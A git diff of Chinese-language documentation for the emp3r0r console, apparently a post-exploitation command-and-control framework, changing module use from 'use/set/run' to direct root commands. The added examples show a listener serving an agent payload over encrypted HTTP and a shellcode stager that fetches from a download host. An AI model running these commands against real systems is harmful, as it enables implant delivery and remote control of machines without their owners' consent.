@@ -15,20 +15,23 @@ emp3r0r 控制台是一个基于 [Cobra](https://github.com/spf13/cobra) 和 [Re
 | `ls_targets`          | 列出所有连接的 agent。                                              |
 | `target <id/tag>`     | 选择一个活动的 agent 进行交互。                                     |
 | `ls_modules`          | 列出所有可用模块。                                                  |
-| `use <module>`        | 选择要使用的模块。                                                  |
+| `<module_name>`       | 直接作为根命令运行模块，并使用其标志。                              |
 | `search <keyword>`    | 按关键字搜索模块。                                                  |
 | `generate`            | 生成新的 agent 二进制文件。使用 `--type`, `--arch`, `--cc` 等标志。 |
 | `debug --level <0-3>` | 设置调试日志级别。                                                  |
 
 ## 模块命令
 
-使用 `use` 选择模块后：
+模块命令是字面根命令。使用 `TAB` 可以补全模块名和标志。
 
-| 命令                   | 描述                     |
-| :--------------------- | :----------------------- |
-| `info`                 | 显示当前模块选项和描述。 |
-| `set <option> <value>` | 设置模块选项的值。       |
-| `run`                  | 执行当前模块。           |
+示例：
+
+```bash
+listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
+shellcode_stager --DOWNLOAD_HOST 10.0.0.10 --DOWNLOAD_PORT 8080
+```
+
+对任何模块命令使用 `--help` 可查看标志和说明。
 
 ## 文件系统命令
 
@@ -63,6 +66,6 @@ emp3r0r 控制台是一个基于 [Cobra](https://github.com/spf13/cobra) 和 [Re
 
 ## 提示
 
-- **上下文感知**：提示符会更改以反映选定的 agent 和模块。
+- **上下文感知**：提示符会更改以反映选定的 agent 和当前工作目录。
 - **历史记录**：使用上/下箭头导航命令历史记录。
 - **快捷方式**：许多命令都有别名（例如，`ls_targets` 可能有更短的别名，请查看 `help`）。
